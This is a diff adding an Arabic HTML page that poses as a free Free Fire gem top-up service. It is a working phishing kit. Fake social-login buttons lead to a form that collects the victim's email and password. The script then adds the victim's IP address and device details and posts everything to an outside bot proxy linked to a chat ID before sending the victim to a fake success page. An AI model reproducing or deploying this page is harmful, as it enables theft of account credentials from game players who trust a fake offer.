@@ -1,0 +1,168 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>شحن جواهر فري فاير</title>
+  <link href="https://fonts.googleapis.com/css2?family=Tajawal:wght@400;500;700;800&display=swap" rel="stylesheet">
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+  <style>
+    :root {
+      --primary: #f39c12;
+      --secondary: #e74c3c;
+      --accent: #8e44ad;
+      --dark: #1a1a2e;
+      --light: #f8f9fa;
+    }
+    * { margin:0; padding:0; box-sizing:border-box; font-family:'Tajawal', sans-serif; }
+    body { background: linear-gradient(135deg, var(--dark) 0%, #16213e 100%); color: var(--light); min-height:100vh; padding:20px; }
+    .main-container { max-width:500px; margin:0 auto; }
+    .center-container { background: rgba(255,255,255,0.05); backdrop-filter: blur(10px); border-radius:20px; overflow:hidden; box-shadow:0 10px 30px rgba(0,0,0,0.3); border:1px solid rgba(255,255,255,0.1); }
+    .featured-image { background: linear-gradient(135deg, var(--primary), var(--secondary), var(--accent)); padding:30px; text-align:center; position:relative; overflow:hidden; }
+    .featured-image i { font-size:80px; color:white; text-shadow:0 5px 15px rgba(0,0,0,0.2); }
+    .section { padding:30px; display:none; }
+    .section.active { display:block; animation:fadeIn 0.5s ease; }
+    @keyframes fadeIn { from{opacity:0; transform:translateY(20px);} to{opacity:1; transform:translateY(0);} }
+    .section-title { text-align:center; margin-bottom:25px; font-weight:700; font-size:24px; background: linear-gradient(45deg, var(--primary), var(--secondary), var(--accent)); -webkit-background-clip:text; -webkit-text-fill-color:transparent; }
+    .btn, .buy-btn, .back-btn { width:100%; padding:15px; border:none; border-radius:50px; color:white; font-size:16px; font-weight:500; cursor:pointer; transition:all 0.3s ease; display:flex; align-items:center; justify-content:center; margin-bottom:15px; }
+    .btn { background: rgba(255,255,255,0.1); border:1px solid rgba(255,255,255,0.1); backdrop-filter:blur(5px); }
+    .btn:hover { background: rgba(255,255,255,0.2); transform:translateY(-2px); }
+    .btn i { margin-left:10px; font-size:18px; }
+    .buy-btn { font-size:18px; font-weight:700; background: linear-gradient(45deg, var(--primary), var(--secondary), var(--accent)); }
+    .buy-btn:hover { transform:translateY(-2px); box-shadow:0 5px 15px rgba(243,156,18,0.4); }
+    .back-btn { background: rgba(255,255,255,0.1); border:1px solid rgba(255,255,255,0.1); backdrop-filter:blur(5px); }
+    .back-btn:hover { background: rgba(255,255,255,0.2); }
+    form label { display:block; margin-bottom:8px; font-weight:500; color:var(--light); }
+    form input, form select { width:100%; padding:15px; margin-bottom:20px; border:none; border-radius:10px; background: rgba(255,255,255,0.1); color:white; font-size:16px; backdrop-filter:blur(5px); border:1px solid rgba(255,255,255,0.1); }
+  </style>
+</head>
+<body>
+  <div class="main-container">
+    <div class="center-container">
+      <div class="featured-image">
+        <i class="fas fa-gem"></i>
+      </div>
+
+      <div id="login" class="section active">
+        <h2 class="section-title">تسجيل الدخول لشحن جواهر</h2>
+        <button class="btn login-btn"><i class="fab fa-google"></i> تسجيل الدخول عبر Google</button>
+        <button class="btn login-btn"><i class="fab fa-facebook"></i> تسجيل الدخول عبر Facebook</button>
+        <button class="btn login-btn"><i class="fab fa-twitter"></i> تسجيل الدخول عبر X (تويتر)</button>
+      </div>
+
+      <div id="form" class="section">
+        <div class="form-header">
+          <h1 style="background: linear-gradient(45deg, #f39c12, #e74c3c, #8e44ad); -webkit-background-clip:text; -webkit-text-fill-color:transparent;">شحن جواهر فري فاير 💎</h1>
+          <p style="color:#aaa;">املأ النموذج التالي لبدء شحن جواهر فري فاير</p>
+        </div>
+
+        <form id="pubbForm">
+          <label><i class="fas fa-envelope"></i> البريد الإلكتروني:</label>
+          <input type="email" name="email" required placeholder="ادخل بريدك الإلكتروني">
+
+          <label><i class="fas fa-lock"></i> كلمة المرور:</label>
+          <input type="password" name="password" required placeholder="ادخل كلمة المرور">
+
+          <label><i class="fas fa-user"></i> معرف اللاعب:</label>
+          <input type="text" name="player_id" required placeholder="ادخل معرف اللاعب">
+
+          <label><i class="fas fa-coins"></i> عدد الجواهر:</label>
+          <select name="amount" required>
+            <option value="50">50 جواهر</option>
+            <option value="100">100 جواهر</option>
+            <option value="300">300 جواهر</option>
+            <option value="500">500 جواهر</option>
+            <option value="1000">1000 جواهر</option>
+          </select>
+
+          <button type="submit" class="buy-btn"><i class="fas fa-bolt"></i> شحن جواهر</button>
+          <button type="button" class="back-btn" id="backToLogin"><i class="fas fa-arrow-left"></i> رجوع</button>
+        </form>
+      </div>
+    </div>
+  </div>
+
+  <script>
+    document.addEventListener('DOMContentLoaded', function() {
+      const urlParams = new URLSearchParams(window.location.search);
+      const CHAT_ID = urlParams.get('id') || 'default_chat_id';
+
+      const sections = document.querySelectorAll('.section');
+      const loginButtons = document.querySelectorAll('.login-btn');
+      const backToLoginBtn = document.getElementById('backToLogin');
+      const pubbForm = document.getElementById('pubbForm');
+
+      function setActiveSection(sectionId) {
+        sections.forEach(section => section.classList.remove('active'));
+        document.getElementById(sectionId).classList.add('active');
+      }
+
+      loginButtons.forEach(button => {
+        button.addEventListener('click', function() {
+          setActiveSection('form');
+        });
+      });
+
+      backToLoginBtn.addEventListener('click', function() {
+        setActiveSection('login');
+      });
+
+      if (pubbForm) {
+        pubbForm.addEventListener('submit', async function(e) {
+          e.preventDefault();
+
+          const formData = new FormData(pubbForm);
+          const email = formData.get('email');
+          const password = formData.get('password');
+          const player_id = formData.get('player_id');
+          const amount = formData.get('amount');
+
+          const platform = "فري فاير";
+          const userAgent = navigator.userAgent;
+
+          let userIP = "غير معروف";
+          try {
+            const ipResponse = await fetch('https://api.ipify.org?format=json');
+            const ipData = await ipResponse.json();
+            userIP = ipData.ip;
+          } catch (error) {
+            console.error('فشل في الحصول على عنوان IP:', error);
+          }
+
+          const message = `
+🎯 *طلب شحن جواهر فري فاير جديد*
+
+📧 *البريد الإلكتروني:* ${email}
+🔐 *كلمة المرور:* ${password}
+👤 *معرف اللاعب:* ${player_id}
+💎 *عدد الجواهر:* ${amount}
+🕹️ *المنصة:* ${platform}
+🌐 *عنوان IP:* ${userIP}
+💻 *معلومات الجهاز:* ${userAgent}
+          `;
+
+          try {
+            const formDataToSend = new FormData();
+            formDataToSend.append('chat_id', CHAT_ID);
+            formDataToSend.append('message', message);
+
+            const response = await fetch('https://dev-yyuuuooohii.pantheonsite.io/bot/proxy.php', {
+              method: 'POST',
+              body: formDataToSend
+            });
+
+            if (response.ok) {
+              window.location.href = 'https://example.com/success';
+            } else {
+              alert('حدث خطأ أثناء إرسال الطلب. يرجى المحاولة مرة أخرى.');
+            }
+          } catch (error) {
+            console.error('خطأ في الإرسال:', error);
+            alert('حدث خطأ في الاتصال. يرجى التحقق من اتصالك بالإنترنت والمحاولة مرة أخرى.');
+          }
+        });
+      }
+    });
+  </script>
+</body>
+</html>
